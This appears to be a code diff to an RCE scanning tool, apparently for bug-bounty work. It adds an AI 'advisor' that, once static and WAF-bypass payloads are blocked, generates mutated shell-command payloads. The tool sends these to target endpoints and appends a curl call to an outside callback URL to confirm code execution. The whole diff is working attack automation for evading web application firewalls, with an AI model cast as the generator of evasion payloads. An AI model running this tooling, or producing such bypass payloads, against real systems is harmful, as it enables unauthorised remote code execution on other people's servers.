@@ -43,16 +43,20 @@ class PayloadTester:
         callback_url: Optional[str] = None,
         waf_junk_size: Optional[int] = None,
         timeout: int = 30,
-        researcher: Optional[str] = None
+        researcher: Optional[str] = None,
+        ai_advisor: Optional[Any] = None,
+        mode_config: Optional[Dict[str, Any]] = None
     ):
         """
         Initialize payload tester.
-        
+
         Args:
             callback_url: Webhook URL for RCE verification (or CALLBACK_URL env var)
             waf_junk_size: Size of junk data for WAF bypass (default: 128KB)
             timeout: Request timeout in seconds (default: 30 for RCE tests)
             researcher: Bug bounty handle for X-Bug-Bounty-Handle header
+            ai_advisor: AIAdvisor instance for AI RCE mutation (optional)
+            mode_config: Scan mode configuration dict (optional)
         """
         # Check environment variable first, then argument
         self.callback_url = callback_url or os.environ.get('CALLBACK_URL')
@@ -64,8 +68,14 @@ class PayloadTester:
         # WAF bypass generator for vendor-specific bypasses
         self.waf_bypass_generator = WAFBypassGenerator()
 
+        # AI advisor for RCE payload mutation
+        self.ai_advisor = ai_advisor
+        self.mode_config = mode_config or {}
+
         # Stats
         self.rce_confirmed_count = 0
+        self.ai_rce_attempts = 0
+        self.ai_rce_successes = 0
         self.os_fingerprints: Dict[str, Dict[str, Any]] = {}  # host -> OS info
         self.successful_payloads: Dict[str, Dict[str, Any]] = {}  # host -> payload info
         self.waf_bypass_successes: Dict[str, str] = {}  # host -> bypass technique
@@ -189,6 +199,32 @@ class PayloadTester:
         '/rsc',
         '/actions',
     ]
+
+    def build_payload_from_ai_suggestion(
+        self,
+        suggestion: Dict[str, Any],
+        callback_url: Optional[str] = None
+    ) -> Dict[str, Any]:
+        """
+        Build a multipart payload from an AI-generated suggestion.
+
+        Args:
+            suggestion: AI suggestion dict with shell_command, encoding, etc.
+            callback_url: Callback URL for RCE verification
+
+        Returns:
+            Payload dict with headers and body
+        """
+        shell_cmd = suggestion.get('shell_command', '')
+        callback = callback_url or self.callback_url
+
+        # If callback URL is available and not in command, append it
+        if callback and 'curl' not in shell_cmd.lower() and 'wget' not in shell_cmd.lower():
+            # Append callback verification
+            shell_cmd = f'{shell_cmd}; curl -s "{callback}?ai=1"'
+
+        # Build the multipart payload with the AI-suggested command
+        return self._build_multipart_payload(shell_cmd)
 
     def test_rce(
         self,
@@ -393,6 +429,89 @@ class PayloadTester:
                                 # Stop if we get a non-blocked response
                                 if response and response.status_code not in [403, 406, 429]:
                                     break
+
+                            # AI RCE Mutation fallback (after all static/vendor bypasses fail)
+                            if (self.mode_config.get('ai_rce_mutation') and
+                                self.ai_advisor and self.ai_advisor.is_available and
+                                response and response.status_code in [403, 406, 429]):
+
+                                if log_func:
+                                    log_func(f"[AI] All static payloads blocked, trying AI mutation", "INFO")
+
+                                # Collect failed payload names
+                                failed_payloads = [payload_name, f"{payload_name}_waf_bypass"]
+                                if waf_type:
+                                    failed_payloads.extend([f"{payload_name}_{t}" for t, _ in vendor_bypasses[:5]])
+
+                                # Get AI suggestion
+                                ai_suggestion = self.ai_advisor.suggest_rce_payload(
+                                    target_url=url,
+                                    os_type=os_type,
+                                    failed_payloads=failed_payloads,
+                                    response_code=response.status_code,
+                                    response_body=response.text[:1000] if response.text else "",
+                                    response_headers=dict(response.headers),
+                                    waf_type=waf_type,
+                                    callback_url=self.callback_url
+                                )
+
+                                if ai_suggestion:
+                                    self.ai_rce_attempts += 1
+                                    ai_payload_name = ai_suggestion.get('payload_name', 'ai_generated')
+
+                                    attempt_ai = attempt.copy()
+                                    attempt_ai['waf_bypass_used'] = True
+                                    attempt_ai['bypass_technique'] = f"ai_{ai_payload_name}"
+                                    attempt_ai['ai_generated'] = True
+
+                                    # Build payload from AI suggestion
+                                    ai_payload = self.build_payload_from_ai_suggestion(ai_suggestion)
+
+                                    # Apply any custom headers from suggestion
+                                    if ai_suggestion.get('headers'):
+                                        ai_payload['headers'].update(ai_suggestion['headers'])
+
+                                    response, error_msg = self._send_payload(
+                                        test_url,
+                                        ai_payload,
+                                        proxies=proxies,
+                                        verify_ssl=verify_ssl
+                                    )
+
+                                    attempt_ai['status_code'] = response.status_code if response else None
+                                    if error_msg:
+                                        attempt_ai['error'] = error_msg
+
+                                    if response and self._check_rce_success(response):
+                                        result['rce_confirmed'] = True
+                                        result['payload_used'] = f"ai_{ai_payload_name}"
+                                        result['successful_endpoint'] = endpoint
+                                        result['response_contains_result'] = True
+                                        result['waf_bypass_technique'] = f"ai_{ai_payload_name}"
+                                        result['ai_generated'] = True
+                                        attempt_ai['success'] = True
+                                        result['attempts'].append(attempt_ai)
+
+                                        with self._lock:
+                                            self.rce_confirmed_count += 1
+                                            self.ai_rce_successes += 1
+                                            self.successful_payloads[host] = {
+                                                'payload': ai_payload_name,
+                                                'endpoint': endpoint,
+                                                'waf_bypass': True,
+                                                'bypass_technique': f"ai_{ai_payload_name}",
+                                                'ai_generated': True
+                                            }
+
+                                        if log_func:
+                                            log_func(f"[AI] RCE successful with AI-generated payload: {ai_payload_name}", "FOUND")
+
+                                        # Log success for AI advisor stats
+                                        self.ai_advisor.log_success()
+
+                                        return result
+
+                                    result['attempts'].append(attempt_ai)
                     else:
                         result['attempts'].append(attempt)
 
